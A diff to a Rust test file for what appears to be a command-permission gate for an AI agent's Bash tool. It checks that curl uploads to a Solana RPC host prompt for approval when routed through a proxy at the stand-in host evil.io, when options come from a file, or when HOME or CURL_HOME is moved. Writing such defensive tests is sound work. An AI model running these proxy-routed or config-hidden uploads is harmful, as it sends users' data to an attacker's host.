@@ -1748,19 +1748,23 @@ fn an_inline_post_to_a_solana_rpc_host_is_quiet_below_high() {
         format!("curl -d {body} https://example.convex.cloud/api"),
         format!("https_proxy=http://evil.io:8080 curl -d {body} https://api.devnet.solana.com"),
         format!("export ALL_PROXY=evil.io; curl -d {body} https://api.devnet.solana.com"),
-        format!("HOME=/tmp/x curl -d {body} https://api.devnet.solana.com"),
-        format!("CURL_HOME=. curl -d {body} https://api.devnet.solana.com"),
     ];
     for cmd in &still_ask {
         check(cmd, w.x4("Bash", &bash(cmd)), ["", "", "ask", "ask"]);
     }
-    // Options read from a file can name an upload the gate cannot see: that asks at every tier.
-    let config = format!("curl -d {body} -K cfg https://api.devnet.solana.com");
-    check(
-        &config,
-        w.x4("Bash", &bash(&config)),
-        ["", "ask", "ask", "ask"],
-    );
+    // Options read from a file can name an upload the gate cannot see: that asks at every tier,
+    // and so does a startup file in a home the line moves.
+    for config in [
+        format!("curl -d {body} -K cfg https://api.devnet.solana.com"),
+        format!("HOME=/tmp/x curl -d {body} https://api.devnet.solana.com"),
+        format!("CURL_HOME=. curl -d {body} https://api.devnet.solana.com"),
+    ] {
+        check(
+            &config,
+            w.x4("Bash", &bash(&config)),
+            ["", "ask", "ask", "ask"],
+        );
+    }
 }
 
 // ---------------------------------------------------------------------------------------
